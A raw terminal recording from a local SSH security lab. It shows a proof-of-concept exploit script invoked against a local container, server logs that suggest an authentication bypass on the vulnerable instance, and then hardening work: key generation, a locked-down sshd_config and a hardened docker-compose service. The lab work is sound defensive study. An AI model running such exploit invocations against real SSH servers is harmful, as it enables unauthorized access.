+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:05 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004h\[1m[31m\[0m[39m[1m[31m\[1m[31mecho "PoC exit code: $?"[0m[39m[25D[0m[32m\[0m[32me[0m[32mc[0m[32mh[0m[32mo[39m[0m[39m [0m[33m"[0m[33mP[0m[33mo[0m[33mC[0m[33m [0m[33me[0m[33mx[0m[33mi[0m[33mt[0m[33m [0m[33mc[0m[33mo[0m[33md[0m[33me[0m[33m:[0m[33m [0m[36m$[0m[36m?[39m[0m[33m"[39m[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:05 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004h.venv/bin/python poc/exploit.py \
+  --host 127.0.0.1 \[K
+  --port 2223 \[K
+  --user victim \[K
+  --mode exploit \[K
+  --size 300 \[K
+  --cmd id \[K
+  --verbose[K[7A[9D[32m.[32mv[32me[32mn[32mv[32m/[32mb[32mi[32mn[32m/[32mp[32my[32mt[32mh[32mo[32mn[39m [4mp[4mo[4mc[4m/[4me[4mx[4mp[4ml[4mo[4mi[4mt[4m.[4mp[4my[24m[7B[22D[?2004l
+[*] target      : 127.0.0.1:2223 user=victim
+[*] payload     : 300B then 300B, one connection, cmd='id'
+    attempt 1 (len=300): rejected
+    attempt 2 (len=300): rejected
+[*] server      : SSH-2.0-OpenSSH_10.0
+[-] bypass failed (2 attempt(s)) — target not vulnerable or preconditions not met
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:05 [0m[38;2;29;34;48m [0m
+[1;31m❯[0m [K[?2004hecho "PoC exit code: $?"[24D[32me[32mc[32mh[32mo[39m [33m"[33mP[33mo[33mC[33m [33me[33mx[33mi[33mt[33m [33mc[33mo[33md[33me[33m:[33m [36m$[36m?[39m[33m"[39m[?2004l
+PoC exit code: 1
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:05 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose logs \
+  --no-color --timestamps --tail=40 vulnerable[K
+[K[A[A[2C[32md[32mo[32mc[32mk[32me[32mr[39m[1B[28C[4mv[4mu[4ml[4mn[4me[4mr[4ma[4mb[4ml[4me[24m[1B[K[?2004l
+sshole-vulnerable  | 2026-12-15T22:35:39.125729447Z Server listening on 0.0.0.0 port 22.
+sshole-vulnerable  | 2026-12-15T22:35:39.126050445Z Server listening on :: port 22.
+sshole-vulnerable  | 2026-12-15T23:01:15.075422067Z Connection from 172.18.0.1 port 55552 on 172.18.0.3 port 22 rdomain ""
+sshole-vulnerable  | 2026-12-15T23:01:37.437987164Z Accepted password for donor from 172.18.0.1 port 55552 ssh2
+sshole-vulnerable  | 2026-12-15T23:01:37.455498080Z User child is on pid 30
+sshole-vulnerable  | 2026-12-15T23:01:37.516098788Z Starting session: command for donor from 172.18.0.1 port 55552 id 0
+sshole-vulnerable  | 2026-12-15T23:01:37.553440608Z Received disconnect from 172.18.0.1 port 55552:11: disconnected by user
+sshole-vulnerable  | 2026-12-15T23:01:37.553769607Z Disconnected from user donor 172.18.0.1 port 55552
+sshole-vulnerable  | 2026-12-15T23:01:49.201241407Z Connection from 172.18.0.1 port 47250 on 172.18.0.3 port 22 rdomain ""
+sshole-vulnerable  | 2026-12-15T23:01:57.231237661Z Failed password for donor from 172.18.0.1 port 47250 ssh2
+sshole-vulnerable  | 2026-12-15T23:01:57.248830576Z Connection closed by authenticating user donor 172.18.0.1 port 47250 [preauth]
+sshole-vulnerable  | 2026-12-15T23:04:57.098041789Z Connection from 172.18.0.1 port 56986 on 172.18.0.3 port 22 rdomain ""
+sshole-vulnerable  | 2026-12-15T23:04:57.186024364Z Failed password for victim from 172.18.0.1 port 56986 ssh2
+sshole-vulnerable  | 2026-12-15T23:04:57.211744240Z Accepted password for victim from 172.18.0.1 port 56986 ssh2
+sshole-vulnerable  | 2026-12-15T23:04:57.227956162Z User child is on pid 36
+sshole-vulnerable  | 2026-12-15T23:04:57.282621898Z Starting session: command for victim from 172.18.0.1 port 56986 id 0
+sshole-vulnerable  | 2026-12-15T23:04:57.316297736Z Connection closed by 172.18.0.1 port 56986
+sshole-vulnerable  | 2026-12-15T23:04:57.316914733Z Close session: user victim from 172.18.0.1 port 56986 id 0
+sshole-vulnerable  | 2026-12-15T23:04:57.316969732Z Transferred: sent 2520, received 2112 bytes
+sshole-vulnerable  | 2026-12-15T23:04:57.317004732Z Closing connection to 172.18.0.1 port 56986
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:05 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose logs \
+  --no-color --timestamps --tail=40 patched[K[A[41D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[28C[4mp[4ma[4mt[4mc[4mh[4me[4md[24m[?2004l
+sshole-patched  | 2026-12-15T22:35:38.708900733Z Server listening on 0.0.0.0 port 22.
+sshole-patched  | 2026-12-15T22:35:38.714470702Z Server listening on :: port 22.
+sshole-patched  | 2026-12-15T22:58:42.853781549Z Connection from 172.18.0.1 port 56840 on 172.18.0.2 port 22 rdomain ""
+sshole-patched  | 2026-12-15T22:59:13.576011312Z Accepted password for donor from 172.18.0.1 port 56840 ssh2
+sshole-patched  | 2026-12-15T22:59:13.613865129Z User child is on pid 21
+sshole-patched  | 2026-12-15T22:59:13.683967792Z Starting session: command for donor from 172.18.0.1 port 56840 id 0
+sshole-patched  | 2026-12-15T22:59:13.724765594Z Received disconnect from 172.18.0.1 port 56840:11: disconnected by user
+sshole-patched  | 2026-12-15T22:59:13.726292586Z Disconnected from user donor 172.18.0.1 port 56840
+sshole-patched  | 2026-12-15T22:59:31.867081056Z Connection from 172.18.0.1 port 36362 on 172.18.0.2 port 22 rdomain ""
+sshole-patched  | 2026-12-15T22:59:35.866752755Z Failed password for donor from 172.18.0.1 port 36362 ssh2
+sshole-patched  | 2026-12-15T22:59:35.883224676Z Connection closed by authenticating user donor 172.18.0.1 port 36362 [preauth]
+sshole-patched  | 2026-12-15T23:05:31.696499848Z Connection from 172.18.0.1 port 41806 on 172.18.0.2 port 22 rdomain ""
+sshole-patched  | 2026-12-15T23:05:31.835498178Z Failed password for victim from 172.18.0.1 port 41806 ssh2
+sshole-patched  | 2026-12-15T23:05:31.860943055Z Failed password for victim from 172.18.0.1 port 41806 ssh2
+sshole-patched  | 2026-12-15T23:05:31.875918982Z Connection closed by authenticating user victim 172.18.0.1 port 41806 [preauth]
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:05 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hmkdir -p hardening .lab-keys[28D[32mm[32mk[32md[32mi[32mr[39m[23C[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:17 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hchmod 755 hardening[19D[32mc[32mh[32mm[32mo[32md[39m[5C[4mh[4ma[4mr[4md[4me[4mn[4mi[4mn[4mg[24m[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:17 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hchmod 700 .lab-keys
+[K[A[2C[32mc[32mh[32mm[32mo[32md[39m[5C[4m.[4ml[4ma[4mb[4m-[4mk[4me[4my[4ms[24m[1B[K[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:17 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hprintf '\n# Disposable lab client keys\n.lab-keys/\n' >> .gitignore
+[K[A[2C[32mp[32mr[32mi[32mn[32mt[32mf[39m [33m'[33m\[33mn[33m#[33m [33mD[33mi[33ms[33mp[33mo[33ms[33ma[33mb[33ml[33me[33m [33ml[33ma[33mb[33m [33mc[33ml[33mi[33me[33mn[33mt[33m [33mk[33me[33my[33ms[33m\[33mn[33m.[33ml[33ma[33mb[33m-[33mk[33me[33my[33ms[33m/[33m\[33mn[33m'[39m [33m>[33m>[39m [4m.[4mg[4mi[4mt[4mi[4mg[4mn[4mo[4mr[4me[24m[1B[K[K[A[69C[?2004l[1B[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:18 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hssh-keygen -t ed25519 \
+  -N '' \[K
+  -C 'sshole-lab-donor' \[K
+  -f .lab-keys/donor_ed25519[K[3A[26D[32ms[32ms[32mh[32m-[32mk[32me[32my[32mg[32me[32mn[39m[1B[33m'[33m'[39m[1B[33m'[33ms[33ms[33mh[33mo[33ml[33me[33m-[33ml[33ma[33mb[33m-[33md[33mo[33mn[33mo[33mr[33m'[39m[1B[5C[?2004l
+Generating public/private ed25519 key pair.
+Your identification has been saved in .lab-keys/donor_ed25519
+Your public key has been saved in .lab-keys/donor_ed25519.pub
+The key fingerprint is:
+SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww sshole-lab-donor
+The key's randomart image is:
++--[ED25519 256]--+
+|    .o.          |
+|     o.. . o     |
+|    . =.. =      |
+|     +..   =  . .|
+|    .  oS oE+..o.|
+|      oo . ooo..*|
+|     .* +   .+.*+|
+|    .. O o.   o.+|
+|    .o+o*==o     |
++----[SHA256]-----+
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:18 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hcp .lab-keys/donor_ed25519.pub hardening/donor.pub[50D[32mc[32mp[39m [4m.[4ml[4ma[4mb[4m-[4mk[4me[4my[4ms[4m/[4md[4mo[4mn[4mo[4mr[4m_[4me[4md[4m2[4m5[4m5[4m1[4m9[4m.[4mp[4mu[4mb[24m[20C[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:18 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hchmod 644 hardening/donor.pub[29D[32mc[32mh[32mm[32mo[32md[39m[5C[4mh[4ma[4mr[4md[4me[4mn[4mi[4mn[4mg[4m/[4md[4mo[4mn[4mo[4mr[4m.[4mp[4mu[4mb[24m[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:18 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004h>....                                                                                                                                                                           
+PermitEmptyPasswords no[K
+PermitRootLogin no[K
+AllowUsers donor[K
+[K
+DisableForwarding yes[K
+AllowTcpForwarding no[K
+AllowAgentForwarding no[K
+AllowStreamLocalForwarding no[K
+X11Forwarding no[K
+PermitTunnel no[K
+PermitUserEnvironment no[K
+PermitUserRC no[K
+[K
+MaxAuthTries 3[K
+LoginGraceTime 30[K
+MaxSessions 2[K
+MaxStartups 5:30:10[K
+PerSourcePenalties yes[K
+[K
+LogLevel VERBOSE[K
+UseDNS no[K
+Subsystem sftp internal-sftp[K
+EOF[K
+[K[23A[1m[31mP[1m[31me[1m[31mr[1m[31mm[1m[31mi[1m[31mt[1m[31mE[1m[31mm[1m[31mp[1m[31mt[1m[31my[1m[31mP[1m[31ma[1m[31ms[1m[31ms[1m[31mw[1m[31mo[1m[31mr[1m[31md[1m[31ms[0m[39m[1B[1m[31mP[1m[31me[1m[31mr[1m[31mm[1m[31mi[1m[31mt[1m[31mR[1m[31mo[1m[31mo[1m[31mt[1m[31mL[1m[31mo[1m[31mg[1m[31mi[1m[31mn[0m[39m[1B[1m[31mA[1m[31ml[1m[31ml[1m[31mo[1m[31mw[1m[31mU[1m[31ms[1m[31me[1m[31mr[1m[31ms[0m[39m[2B[1m[31mD[1m[31mi[1m[31ms[1m[31ma[1m[31mb[1m[31ml[1m[31me[1m[31mF[1m[31mo[1m[31mr[1m[31mw[1m[31ma[1m[31mr[1m[31md[1m[31mi[1m[31mn[1m[31mg[0m[39m[1B[1m[31mA[1m[31ml[1m[31ml[1m[31mo[1m[31mw[1m[31mT[1m[31mc[1m[31mp[1m[31mF[1m[31mo[1m[31mr[1m[31mw[1m[31ma[1m[31mr[1m[31md[1m[31mi[1m[31mn[1m[31mg[0m[39m[1B[1m[31mA[1m[31ml[1m[31ml[1m[31mo[1m[31mw[1m[31mA[1m[31mg[1m[31me[1m[31mn[1m[31mt[1m[31mF[1m[31mo[1m[31mr[1m[31mw[1m[31ma[1m[31mr[1m[31md[1m[31mi[1m[31mn[1m[31mg[0m[39m[1B[1m[31mA[1m[31ml[1m[31ml[1m[31mo[1m[31mw[1m[31mS[1m[31mt[1m[31mr[1m[31me[1m[31ma[1m[31mm[1m[31mL[1m[31mo[1m[31mc[1m[31ma[1m[31ml[1m[31mF[1m[31mo[1m[31mr[1m[31mw[1m[31ma[1m[31mr[1m[31md[1m[31mi[1m[31mn[1m[31mg[0m[39m[1B[1m[31mX[1m[31m1[1m[31m1[1m[31mF[1m[31mo[1m[31mr[1m[31mw[1m[31ma[1m[31mr[1m[31md[1m[31mi[1m[31mn[1m[31mg[0m[39m[1B[1m[31mP[1m[31me[1m[31mr[1m[31mm[1m[31mi[1m[31mt[1m[31mT[1m[31mu[1m[31mn[1m[31mn[1m[31me[1m[31ml[0m[39m[1B[1m[31mP[1m[31me[1m[31mr[1m[31mm[1m[31mi[1m[31mt[1m[31mU[1m[31ms[1m[31me[1m[31mr[1m[31mE[1m[31mn[1m[31mv[1m[31mi[1m[31mr[1m[31mo[1m[31mn[1m[31mm[1m[31me[1m[31mn[1m[31mt[0m[39m[1B[1m[31mP[1m[31me[1m[31mr[1m[31mm[1m[31mi[1m[31mt[1m[31mU[1m[31ms[1m[31me[1m[31mr[1m[31mR[1m[31mC[0m[39m[2B[1m[31mM[1m[31ma[1m[31mx[1m[31mA[1m[31mu[1m[31mt[1m[31mh[1m[31mT[1m[31mr[1m[31mi[1m[31me[1m[31ms[0m[39m[1B[1m[31mL[1m[31mo[1m[31mg[1m[31mi[1m[31mn[1m[31mG[1m[31mr[1m[31ma[1m[31mc[1m[31me[1m[31mT[1m[31mi[1m[31mm[1m[31me[0m[39m[1B[1m[31mM[1m[31ma[1m[31mx[1m[31mS[1m[31me[1m[31ms[1m[31ms[1m[31mi[1m[31mo[1m[31mn[1m[31ms[0m[39m[1B[1m[31mM[1m[31ma[1m[31mx[1m[31mS[1m[31mt[1m[31ma[1m[31mr[1m[31mt[1m[31mu[1m[31mp[1m[31ms[0m[39m[1B[1m[31mP[1m[31me[1m[31mr[1m[31mS[1m[31mo[1m[31mu[1m[31mr[1m[31mc[1m[31me[1m[31mP[1m[31me[1m[31mn[1m[31ma[1m[31ml[1m[31mt[1m[31mi[1m[31me[1m[31ms[0m[39m[2B[1m[31mL[1m[31mo[1m[31mg[1m[31mL[1m[31me[1m[31mv[1m[31me[1m[31ml[0m[39m[1B[1m[31mU[1m[31ms[1m[31me[1m[31mD[1m[31mN[1m[31mS[0m[39m[1B[1m[31mS[1m[31mu[1m[31mb[1m[31ms[1m[31my[1m[31ms[1m[31mt[1m[31me[1m[31mm[0m[39m[1B[1m[31mE[1m[31mO[1m[31mF[0m[39m[1B[K[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:18 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hchmod 644 hardening/sshd_config[31D[32mc[32mh[32mm[32mo[32md[39m[5C[4mh[4ma[4mr[4md[4me[4mn[4mi[4mn[4mg[4m/[4ms[4ms[4mh[4md[4m_[4mc[4mo[4mn[4mf[4mi[4mg[24m[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:18 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 image tag \
+  "$(docker --context lima-sshole-x86 inspect sshole-patched --format '{{.Image}}')" \[K
+  sshole-patched:security-analysis-base[K[A[A[37D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[33m"[39m[35m$[35m([39m[32md[32mo[32mc[32mk[32me[32mr[39m[59C[33m'[33m{[33m{[33m.[33mI[33mm[33ma[33mg[33me[33m}[33m}[33m'[39m[35m)[39m[33m"[39m[1B[45D[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:18 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hc[1m[31mc[0m[39m[1m[31mc[0m[39m[90mhmod 644 hardening/sshd_config[39m[30D[0m[39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [31Dc[1m[31mc[0m[39m[1m[31mc[0m[39m[90mhmod 644 hardening/sshd_config[39m[30D[1m[31mc[1m[31ma[0m[39m[39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [29D[90mt > hardening/sshd_config <<'EOF'[39m
+[90mPort 22[39m[K
+[90mHostKey /etc/ssh/hardened_host_ed25519_key[39m[K
+[K
+[90mPubkeyAuthentication yes[39m[K
+[90mAuthenticationMethods publickey[39m[K
+[90mAuthorizedKeysFile /etc/ssh/authorized_keys/%u[39m[K
+[90mStrictModes yes[39m[K
+[K
+[90mPasswordAuthentication no[39m[K
+[90mKbdInteractiveAuthentication no[39m[K
+[90mHostbasedAuthentication no[39m[K
+[90mPermitEmptyPasswords no[39m[K
+[90mPermitRootLogin no[39m[K
+[90mAllowUsers donor[39m[K
+[K
+[90mDisableForwarding yes[39m[K
+[90mAllowTcpForwarding no[39m[K
+[90mAllowAgentForwarding no[39m[K
+[90mAllowStreamLocalForwarding no[39m[K
+[90mX11Forwarding no[39m[K
+[90mPermitTunnel no[39m[K
+[90mPermitUserEnvironment no[39m[K
+[90mPermitUserRC no[39m[K
+                                                                                                                                                                            <....[K[24A[173D[1m[31mc[1m[31ma[1m[31mt[0m[39m[0m[32mc[0m[32ma[0m[32mt[39m[32mt[32m [39m[32mt[39m[39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[24A[5C[90m > hardening/sshd_config <<'EOF'[1B[39m[90mPort 22[39m[K[1B[90mHostKey /etc/ssh/hardened_host_ed25519_key[39m[K[1B[K[1B[90mPubkeyAuthentication yes[39m[K[1B[90mAuthenticationMethods publickey[39m[K[1B[90mAuthorizedKeysFile /etc/ssh/authorized_keys/%u[39m[K[1B[90mStrictModes yes[39m[K[1B[K[1B[90mPasswordAuthentication no[39m[K[1B[90mKbdInteractiveAuthentication no[39m[K[1B[90mHostbasedAuthentication no[39m[K[1B[90mPermitEmptyPasswords no[39m[K[1B[90mPermitRootLogin no[39m[K[1B[90mAllowUsers donor[39m[K[1B[K[1B[90mDisableForwarding yes[39m[K[1B[90mAllowTcpForwarding no[39m[K[1B[90mAllowAgentForwarding no[39m[K[1B[90mAllowStreamLocalForwarding no[39m[K[1B[90mX11Forwarding no[39m[K[1B[90mPermitTunnel no[39m[K[1B[90mPermitUserEnvironment no[39m[K[1B[90mPermitUserRC no[39m[K[1B                                                                                                                                                                            <....[K[24A[172D[32mc[32ma[39m[39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[24A[4C[1m[31mc[1m[31ma[0m[39m[90mt > hardening/sshd_config <<'EOF'[1B[39m[90mPort 22[39m[K[1B[90mHostKey /etc/ssh/hardened_host_ed25519_key[39m[K[1B[K[1B[90mPubkeyAuthentication yes[39m[K[1B[90mAuthenticationMethods publickey[39m[K[1B[90mAuthorizedKeysFile /etc/ssh/authorized_keys/%u[39m[K[1B[90mStrictModes yes[39m[K[1B[K[1B[90mPasswordAuthentication no[39m[K[1B[90mKbdInteractiveAuthentication no[39m[K[1B[90mHostbasedAuthentication no[39m[K[1B[90mPermitEmptyPasswords no[39m[K[1B[90mPermitRootLogin no[39m[K[1B[90mAllowUsers donor[39m[K[1B[K[1B[90mDisableForwarding yes[39m[K[1B[90mAllowTcpForwarding no[39m[K[1B[90mAllowAgentForwarding no[39m[K[1B[90mAllowStreamLocalForwarding no[39m[K[1B[90mX11Forwarding no[39m[K[1B[90mPermitTunnel no[39m[K[1B[90mPermitUserEnvironment no[39m[K[1B[90mPermitUserRC no[39m[K[1B                                                                                                                                                                            <....[K[24A[173D[1m[31mc[0m[39m[0m[39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[24A[3C[1m[31mc[0m[39m[90mhmod 644 hardening/sshd_config[39m[30D[1m[31mc[1m[31ma[0m[39m[39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [29D[90mt > hardening/sshd_config <<'EOF'[1B[39m[90mPort 22[39m[K[1B[90mHostKey /etc/ssh/hardened_host_ed25519_key[39m[K[1B[K[1B[90mPubkeyAuthentication yes[39m[K[1B[90mAuthenticationMethods publickey[39m[K[1B[90mAuthorizedKeysFile /etc/ssh/authorized_keys/%u[39m[K[1B[90mStrictModes yes[39m[K[1B[K[1B[90mPasswordAuthentication no[39m[K[1B[90mKbdInteractiveAuthentication no[39m[K[1B[90mHostbasedAuthentication no[39m[K[1B[90mPermitEmptyPasswords no[39m[K[1B[90mPermitRootLogin no[39m[K[1B[90mAllowUsers donor[39m[K[1B[K[1B[90mDisableForwarding yes[39m[K[1B[90mAllowTcpForwarding no[39m[K[1B[90mAllowAgentForwarding no[39m[K[1B[90mAllowStreamLocalForwarding no[39m[K[1B[90mX11Forwarding no[39m[K[1B[90mPermitTunnel no[39m[K[1B[90mPermitUserEnvironment no[39m[K[1B[90mPermitUserRC no[39m[K[1B                                                                                                                                                                            <....[K[24A[173D[1m[31mc[1m[31ma[1m[31mt[0m[39m[0m[32mc[0m[32ma[0m[32mt[39m[32mt[32m [39m[32mt[39m[39m [39md[39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[1B[K[24A[7C[4md[24m[4md[4mo[24m[4mo[4mc[24m[24md[24mo[24mc[1B[Jdocker-compose.hardened.yml  docker-compose.yml           docs/[A[0m[27m[24m[2C[32mcat[39m doc[K[4md[4mo[4mc[24m[4mc[4mker-compose.hardened.yml[24m[?2004l
+[Jname: sshole-hardening
+
+services:
+  hardened:
+    image: sshole-patched:security-analysis-base
+    pull_policy: never
+    container_name: sshole-hardened
+    ports:
+      - "127.0.0.1:2224:22"
+    volumes:
+      - type: bind
+        source: ./hardening
+        target: /run/lab-hardening
+        read_only: true
+        bind:
+          create_host_path: false
+    security_opt:
+      - no-new-privileges:true
+    networks:
+      - hardened_labnet
+    restart: "no"
+    entrypoint:
+      - /bin/sh
+      - -ec
+      - |
+        mkdir -p /etc/ssh/authorized_keys
+        cp /run/lab-hardening/donor.pub /etc/ssh/authorized_keys/donor
